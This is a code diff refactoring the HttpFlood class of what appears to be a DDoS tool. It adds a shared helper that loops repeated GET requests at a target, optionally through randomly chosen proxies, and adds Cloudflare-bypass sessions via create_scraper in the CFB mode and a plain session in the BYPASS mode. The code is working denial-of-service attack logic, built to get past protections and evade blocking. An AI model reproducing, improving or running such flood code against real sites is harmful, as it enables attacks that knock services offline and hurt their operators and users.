@@ -978,24 +978,27 @@ class HttpFlood(Thread):
                 Tools.send(s, payload)
         Tools.safe_close(s)
 
-    def CFB(self):
+    def _send_http_requests(self, s, pro=None):
         global REQUESTS_SENT, BYTES_SEND
+        for _ in range(self._rpc):
+            if pro:
+                with s.get(self._target.human_repr(),
+                           proxies=pro.asRequest()) as res:
+                    REQUESTS_SENT += 1
+                    BYTES_SEND += Tools.sizeOfRequest(res)
+                    continue
+
+            with s.get(self._target.human_repr()) as res:
+                REQUESTS_SENT += 1
+                BYTES_SEND += Tools.sizeOfRequest(res)
+
+    def CFB(self):
         pro = None
         if self._proxies:
             pro = randchoice(self._proxies)
         s = None
         with suppress(Exception), create_scraper() as s:
-            for _ in range(self._rpc):
-                if pro:
-                    with s.get(self._target.human_repr(),
-                               proxies=pro.asRequest()) as res:
-                        REQUESTS_SENT += 1
-                        BYTES_SEND += Tools.sizeOfRequest(res)
-                        continue
-
-                with s.get(self._target.human_repr()) as res:
-                    REQUESTS_SENT += 1
-                    BYTES_SEND += Tools.sizeOfRequest(res)
+            self._send_http_requests(s, pro)
         Tools.safe_close(s)
 
     def CFBUAM(self):
@@ -1071,23 +1074,12 @@ class HttpFlood(Thread):
         Tools.safe_close(s)
 
     def BYPASS(self):
-        global REQUESTS_SENT, BYTES_SEND
         pro = None
         if self._proxies:
             pro = randchoice(self._proxies)
         s = None
         with suppress(Exception), Session() as s:
-            for _ in range(self._rpc):
-                if pro:
-                    with s.get(self._target.human_repr(),
-                               proxies=pro.asRequest()) as res:
-                        REQUESTS_SENT += 1
-                        BYTES_SEND += Tools.sizeOfRequest(res)
-                        continue
-
-                with s.get(self._target.human_repr()) as res:
-                    REQUESTS_SENT += 1
-                    BYTES_SEND += Tools.sizeOfRequest(res)
+            self._send_http_requests(s, pro)
         Tools.safe_close(s)
 
     def GSB(self):
